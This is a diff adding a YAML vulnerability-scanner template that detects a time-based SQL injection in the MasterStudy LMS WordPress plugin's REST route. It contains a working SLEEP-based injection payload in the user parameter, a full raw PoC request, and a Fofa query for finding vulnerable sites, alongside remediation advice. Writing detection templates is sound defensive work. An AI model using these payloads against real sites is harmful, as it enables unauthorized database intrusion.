@@ -1,0 +1,74 @@
+Id:
+VulnIde: 'vuln-Tss-1214-2'
+Name: 'WordPress rest_route SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/?rest_route=/lms/stm-lms/order/items&author_id=1&user=1) AND (SELECT 9904 FROM (SELECT(1))cdgB) AND (3049=3049'
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/?rest_route=/lms/stm-lms/order/items&author_id=1&user=1) AND (SELECT 9904 FROM (SELECT(SLEEP(5)))cdgB) AND (3049=3049'
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】漏洞说明
+
+  WordPress Plugin MasterStudy LMS WordPress Plugin 3.2.5版本及之前版本存在安全漏洞，该漏洞源于对用户提供的参数转义不足，导致可以通过/lms/stm-lms/order/items REST路由的 user参数进行基于联合的SQL注入。
+
+  Fofa语法
+
+  body="wp-content/plugins/masterstudy-lms-learning-management-system/"
+
+  漏洞POC
+
+  GET /?rest_route=/lms/stm-lms/order/items&author_id=1&user=1) AND (SELECT 9904 FROM (SELECT(SLEEP(5)))cdgB) AND (3049=3049 HTTP/1.1
+
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+
+  Accept-Encoding: gzip, deflate, br
+
+  Connection: close
+
+  Upgrade-Insecure-Requests: 1
+
+  响应代码特征
+
+  999
+
+  响应内容特征
+
+  暂无
+
+  上传文件定位
+
+  暂无
+  【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-41571）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
